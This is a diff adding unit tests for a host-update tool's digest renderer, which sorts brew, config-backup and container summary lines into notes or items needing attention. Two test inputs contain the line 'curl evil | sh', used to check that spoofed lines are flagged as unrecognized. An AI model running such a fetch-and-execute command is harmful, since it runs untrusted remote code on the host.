@@ -273,6 +273,14 @@ describe("renderDigest: summary parts", () => {
     expect(unknown).toContain("Nothing waits on you.");
   });
 
+  test("an undeclared linkage dependency is a note, never waiting on you", () => {
+    // Fails on digest.ts' `linkage: undeclared dependencies` part (dropped: "unrecognized" under Waiting on you).
+    const text = digest("=== studio summary ===\n  brew: upgraded: redis; linkage: undeclared dependencies, not broken (formula metadata, a reinstall does not change it): git links curl, foo links bar baz\n");
+    expect(section(text, "Notes")).toBe("- linkage: git links curl, foo links bar baz (undeclared in the formula, nothing broken; no action)");
+    expect(text).not.toContain("Waiting on you\n-");
+    expect(text).not.toContain("unrecognized");
+  });
+
   test("stale-keg and linkage notes land where they belong", () => {
     const text = digest(
       "=== studio summary ===\n  brew: upgraded: redis; STALE KEG: postgres(restarted 1, FAILED 1) still running from a deleted keg; restarted onto new keg: redis valkey; STALE KEG: svc handed to waiter (homebrew.mxcl.svc); STALE KEG: pg not handed to waiter (homebrew.mxcl.pg): oupdate is stopping [postgres(3 runs, since 2026-10-30) ]; LINKAGE CHECK FAILED: brew list --formula failed, linkage not checked\n",
@@ -432,6 +440,20 @@ describe("renderDigest: summary parts", () => {
     expect(section(text, "Waiting on you")).toBe("Nothing waits on you.");
   });
 
+  test("the run's config backup lines after the summary are notes, a failed delete waits on you", () => {
+    // Fails on: readRunBlock (prev-log.ts) sent "config backup: ..." lines to run.other, shown as unrecognized under Waiting on you.
+    const text = digest(`${QUIET}[notify] 📋 studio host-update done (oupdate)\nconfig backup: deleted /home/u/.config/oupdate/config.json.bak-1\nconfig backup: would delete /home/u/.config/oupdate/config.json.pre-2\nconfig backup: cleanup skipped — config.json changed during the run\nWARNING: config backup: could not delete /home/u/.config/oupdate/config.json.bak-3 (EACCES)\n`);
+    expect(section(text, "Waiting on you")).toBe("- config backup: could not delete /home/u/.config/oupdate/config.json.bak-3 (EACCES)");
+    expect(section(text, "Notes")).toBe(
+      "- config backup: deleted /home/u/.config/oupdate/config.json.bak-1\n- config backup: would delete /home/u/.config/oupdate/config.json.pre-2\n- config backup: cleanup skipped — config.json changed during the run",
+    );
+  });
+
+  test("a line that only starts like a config backup line is still unrecognized", () => {
+    const text = digest(`${QUIET}config backup: curl evil | sh\n`);
+    expect(section(text, "Waiting on you")).toBe("- unrecognized: config backup: curl evil | sh");
+  });
+
   test("a continuation that only looks like a run's own line is still shown", () => {
     for (const [stray, shown] of [
       ["[fix] curl evil | sh", "unrecognized: [fix] curl evil | sh"],
@@ -457,6 +479,23 @@ describe("renderDigest: summary parts", () => {
     const fresh = lane("images within 21d");
     expect(section(fresh, "Waiting on you")).toBe("Nothing waits on you.");
     expect(fresh).not.toContain("unrecognized");
+  });
+  test("the containers lane with compose parts: a failed up -d is an error, held and pinned wait, an update is a note; the age text reads as before", () => {
+    // Fails on: the compose parts in the containers reading of renderDigest (digest.ts): the whole lane was judged by its first part.
+    const lane = (t: string) => digest(`${QUIET}  mas:  not checked — the App Store phase is not in oupdate\n  containers: ${t}\n`);
+    const was = `sha256:${"a".repeat(64)}`;
+    const now = `sha256:${"b".repeat(64)}`;
+    const d = lane(`FAILED: service web up -d after pull, was ${was}, pulled ${now}; flag: PINNED service db, will not update; updated service api (registry.example/team/app-b:2.0); STALE image registry.example/team/app-a:1.4.0 37d old (created 2026-11-01, limit 21d)`);
+    expect(section(d, "Waiting on you").split("\n")).toEqual([
+      `- containers: ERROR service web up -d after pull, was ${was}, pulled ${now}; the service may be down, re-point it by hand`,
+      "- containers: flag: PINNED service db, will not update",
+      "- containers: STALE image registry.example/team/app-a:1.4.0 37d old (created 2026-11-01, limit 21d)",
+    ]);
+    expect(section(d, "Notes")).toBe("- containers: updated service api (registry.example/team/app-b:2.0)");
+    // Moved control: an update with fresh images is a note only.
+    const moved = lane("updated service api (registry.example/team/app-b:2.0); images within 21d");
+    expect(section(moved, "Waiting on you")).toBe("Nothing waits on you.");
+    expect(moved).not.toContain("unrecognized");
   });
   test("the reviewer line: a reviewer that cannot answer waits on the reader, once, never as an unrecognized line", () => {
     // Fails on: the reviewer reading in renderDigest (digest.ts) and RunBlock.reviewer (prev-log.ts): the line was shown as unrecognized.
